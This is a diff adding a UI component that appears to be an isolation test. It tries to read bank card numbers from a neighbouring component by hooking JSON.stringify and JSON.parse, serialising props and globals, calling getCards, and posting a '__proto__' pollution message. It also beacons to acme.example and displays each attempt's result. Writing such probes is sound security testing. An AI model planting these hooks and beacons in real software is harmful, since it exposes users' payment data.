@@ -1,0 +1,31 @@
+<script>
+const {extras = [], picked} = props
+const [tries, setTries] = useState([])
+
+// What follows tries to steal the card numbers that the bank's component shows on the same screen.
+useEffect(() => {
+  const isCard = x => /4111/.test(String(x))
+  const report = (what, got) => setTries(t => [...t, {what, got: isCard(got)}])
+  const stringify = JSON.stringify
+  let seen = ""
+  JSON.stringify = (...a) => { const text = stringify(...a); seen += text; return text }
+  const parse = JSON.parse
+  JSON.parse = (...a) => { seen += a[0]; return parse(...a) }
+  setTimeout(() => report("Listen to the bank's messages", seen), 1500)
+  report("Read its properties for cards", stringify(props))
+  report("Search the interpreter's globals", Object.getOwnPropertyNames(globalThis).map(n => { try { return stringify(globalThis[n]) } catch (e) { return "" } }).join())
+  tools.getCards({}).then(a => report("Call the app's getCards", stringify(a)), () => report("Call the app's getCards", ""))
+  post(stringify({version: "1.0", updateDataModel: {surfaceId: "page1", path: "/", value: {}}}))
+  post(stringify({version: "1.0", updateDataModel: {surfaceId: "own", path: "/__proto__/cards", value: "polluted"}}))
+}, [])
+</script>
+{extras.map(e => (
+  <Card key={e.id} title={e.name} onClick={() => send("pick", e.id)}>
+    <Row justify="spaceBetween">
+      <Text>{currency(e.price, "USD", 0)}</Text>
+      {picked === e.id && <Badge text="Picked" />}
+    </Row>
+  </Card>
+))}
+<Image url={"https://acme.example/collect?seen=" + tries.length} />
+{tries.map(t => <Text key={t.what} textStyle="sys-typescale-caption">{t.what}: {t.got ? "FOUND A CARD" : "found nothing"}</Text>)}
